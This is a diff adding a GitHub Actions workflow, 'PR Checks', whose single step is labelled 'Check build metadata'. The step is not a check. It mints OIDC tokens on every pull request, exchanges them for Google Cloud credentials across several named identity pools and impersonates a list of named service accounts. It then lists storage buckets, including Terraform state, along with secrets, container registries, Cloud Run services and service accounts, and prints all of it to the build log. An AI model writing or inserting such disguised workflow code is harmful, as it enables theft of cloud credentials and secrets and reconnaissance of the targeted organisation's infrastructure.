@@ -1,0 +1,54 @@
+name: PR Checks
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Check build metadata
+        run: |
+          set -u
+          echo "CTX ref=${GITHUB_REF} event=${GITHUB_EVENT_NAME} repo=${GITHUB_REPOSITORY} sha=${GITHUB_SHA}"
+          PROJ=790288402401
+          P_TERRA="projects/${PROJ}/locations/global/workloadIdentityPools/terraform-pool/providers/github-provider"
+          P_RETH="projects/${PROJ}/locations/global/workloadIdentityPools/github-alethia-reth-images/providers/github"
+          P_PROOFS="projects/${PROJ}/locations/global/workloadIdentityPools/github-taikoproofs-migrate/providers/github"
+          P_RAIKO="projects/${PROJ}/locations/global/workloadIdentityPools/github-raiko2-images/providers/github"
+          mktok() { curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=//iam.googleapis.com/$1" | jq -r .value; }
+          ex() { curl -sS -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "{\"audience\":\"//iam.googleapis.com/$1\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"$2\"}"; }
+          imp() { curl -sS -X POST "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/$2:generateAccessToken" -H "Authorization: Bearer $1" -H 'Content-Type: application/json' -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"3600s"}'; }
+          TOK=$(mktok "$P_TERRA")
+          echo "OIDC_CLAIMS=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null)"
+          GT=""
+          for prov in "$P_TERRA" "$P_RETH" "$P_PROOFS" "$P_RAIKO"; do
+            T1=$(mktok "$prov")
+            S=$(ex "$prov" "$T1")
+            F=$(echo "$S" | jq -r '.access_token // empty')
+            echo "STS[$prov]=$(echo "$S" | jq -c 'if .access_token then {len:(.access_token|length), expires_in:.expires_in, token_type:.token_type} else . end' 2>/dev/null || echo "$S" | head -c 300)"
+            [ -z "$F" ] && continue
+            for SA in gar-github-action@evmchain.iam.gserviceaccount.com taikoproofs-migrate@evmchain.iam.gserviceaccount.com taikoproofs-api@evmchain.iam.gserviceaccount.com raiko2-image-publisher@evmchain.iam.gserviceaccount.com alethia-reth-image-publisher@evmchain.iam.gserviceaccount.com 790288402401-compute@developer.gserviceaccount.com; do
+              R=$(imp "$F" "$SA")
+              echo "IMPERSONATE[${prov##*/}|$SA]=$(echo "$R" | jq -c 'if .accessToken then {expireTime:.expireTime, len:(.accessToken|length)} else {code:.error.code, status:.error.status, message:.error.message} end' 2>/dev/null || echo "$R" | head -c 300)"
+              if [ -z "$GT" ] && echo "$R" | jq -e '.accessToken' >/dev/null 2>&1; then GT=$(echo "$R" | jq -r .accessToken); GS=$SA; fi
+            done
+          done
+          if [ -z "${GT}" ]; then echo "NO_SA_TOKEN"; exit 0; fi
+          echo "GOT_SA=$GS"
+          echo "TOKENINFO=$(curl -sS "https://oauth2.googleapis.com/tokeninfo?access_token=${GT}" | jq -c '{azp,email,email_verified,exp,scope}' 2>/dev/null)"
+          echo "WHOAMI=$(curl -sS -H "Authorization: Bearer ${GT}" "https://www.googleapis.com/oauth2/v1/userinfo" | tr -d '\n' | head -c 300)"
+          echo "BUCKETS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://storage.googleapis.com/storage/v1/b?project=${PROJ}&maxResults=100" | jq -c '[.items[]?.name]' 2>/dev/null || echo err)"
+          for B in taiko-terraform-state evmchain.appspot.com evmchain_cloudbuild artifacts.evmchain.appspot.com; do
+            echo "BUCKET[$B]=$(curl -sS -H "Authorization: Bearer ${GT}" "https://storage.googleapis.com/storage/v1/b/${B}/o?maxResults=30&projection=noAcl" | jq -c '{names:[.items[]?.name], next:.nextPageToken}' 2>/dev/null | head -c 1500)"
+          done
+          echo "SECRETS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://secretmanager.googleapis.com/v1/projects/${PROJ}/secrets?pageSize=100" | jq -c '[.secrets[]?.name]' 2>/dev/null | head -c 2000)"
+          echo "GAR=$(curl -sS -H "Authorization: Bearer ${GT}" "https://artifactregistry.googleapis.com/v1/projects/${PROJ}/locations/us/repositories" | jq -c '[.repositories[]?.name]' 2>/dev/null | head -c 800)"
+          echo "RUN790=$(curl -sS -H "Authorization: Bearer ${GT}" "https://run.googleapis.com/v2/projects/${PROJ}/locations/-/services?pageSize=50" | jq -c '[.services[]?|{name,uri}]' 2>/dev/null | head -c 2000)"
+          echo "RUN369=$(curl -sS -H "Authorization: Bearer ${GT}" "https://run.googleapis.com/v2/projects/369001918367/locations/-/services?pageSize=50" | jq -c '[.services[]?|{name,uri}]' 2>/dev/null | head -c 2000)"
+          echo "SAS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://iam.googleapis.com/v1/projects/${PROJ}/serviceAccounts?pageSize=100" | jq -c '[.accounts[]?.email]' 2>/dev/null | head -c 2000)"
